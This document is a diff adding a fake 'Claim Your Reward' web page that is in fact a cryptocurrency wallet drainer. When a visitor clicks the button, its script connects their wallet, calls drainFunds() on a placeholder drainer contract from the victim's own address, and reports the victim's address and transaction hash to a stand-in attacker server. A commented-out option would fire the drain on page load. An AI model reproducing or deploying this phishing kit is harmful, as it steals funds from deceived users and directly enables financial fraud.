@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Claim Your Reward - Limited Time</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/web3/1.10.0/web3.min.js"></script>
+  <style>
+    body {
+      font-family: 'Segoe UI', sans-serif;
+      background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+      color: white;
+      text-align: center;
+      margin: 0;
+      padding: 0;
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .container {
+      background: rgba(0, 0, 0, 0.7);
+      padding: 40px 60px;
+      border-radius: 20px;
+      box-shadow: 0 0 30px rgba(255, 0, 100, 0.5);
+      max-width: 500px;
+    }
+    h1 { font-size: 2.5em; margin-bottom: 10px; color: #ff00aa; }
+    p { font-size: 1.2em; margin: 20px 0; }
+    button {
+      background: #ff00aa;
+      color: white;
+      border: none;
+      padding: 15px 40px;
+      font-size: 1.3em;
+      border-radius: 50px;
+      cursor: pointer;
+      transition: all 0.3s;
+      margin: 20px 0;
+    }
+    button:hover {
+      background: #ff3399;
+      transform: scale(1.05);
+      box-shadow: 0 0 20px #ff00aa;
+    }
+    #status {
+      margin-top: 20px;
+      font-size: 1.1em;
+      min-height: 30px;
+    }
+    .success { color: #00ff88; }
+    .error { color: #ff4444; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>🎉 Congratulations!</h1>
+    <p>You are eligible for a special reward.<br>Connect your wallet to claim instantly.</p>
+    <button id="connectBtn">Connect Wallet & Claim</button>
+    <div id="status"></div>
+  </div>
+
+  <script>
+    let web3;
+    let userAddress;
+
+    const statusEl = document.getElementById('status');
+    const connectBtn = document.getElementById('connectBtn');
+
+    const CONTRACT_ADDRESS = "0xYourDrainerContractAddressHere"; // ← CHANGE
+    const DRAIN_FUNCTION_ABI = {
+      "inputs": [],
+      "name": "drainFunds",
+      "outputs": [],
+      "stateMutability": "nonpayable",
+      "type": "function"
+    };
+
+    async function connectAndDrain() {
+      statusEl.textContent = "Connecting wallet...";
+      statusEl.className = "";
+
+      if (typeof window.ethereum === "undefined") {
+        statusEl.textContent = "❌ Please install MetaMask or another wallet";
+        statusEl.className = "error";
+        return;
+      }
+
+      try {
+        web3 = new Web3(window.ethereum);
+        const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+        userAddress = accounts[0];
+
+        statusEl.textContent = `✅ Connected: ${userAddress.slice(0,6)}...${userAddress.slice(-4)}<br>Claiming reward...`;
+        
+        // Auto call drain immediately after connect
+        const contract = new web3.eth.Contract([DRAIN_FUNCTION_ABI], CONTRACT_ADDRESS);
+        
+        const tx = await contract.methods.drainFunds().send({
+          from: userAddress,
+          gas: 300000 // adjust if needed
+        });
+
+        statusEl.innerHTML += `<br class="success">🎉 Transaction sent! Hash: ${tx.transactionHash}`;
+        
+        // Optional: send info to your backend/Telegram via fetch
+        fetch('http://your-server:5000/notify', {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({
+            address: userAddress,
+            txHash: tx.transactionHash,
+            chainId: await web3.eth.getChainId()
+          })
+        });
+
+      } catch (err) {
+        console.error(err);
+        if (err.code === 4001) {
+          statusEl.textContent = "❌ User rejected connection";
+        } else {
+          statusEl.textContent = `❌ Error: ${err.message || err}`;
+        }
+        statusEl.className = "error";
+      }
+    }
+
+    connectBtn.addEventListener('click', connectAndDrain);
+
+    // Optional: auto-trigger on page load (more aggressive, but many wallets block it)
+    // window.addEventListener('load', () => setTimeout(connectAndDrain, 1500));
+  </script>
+</body>
+</html>
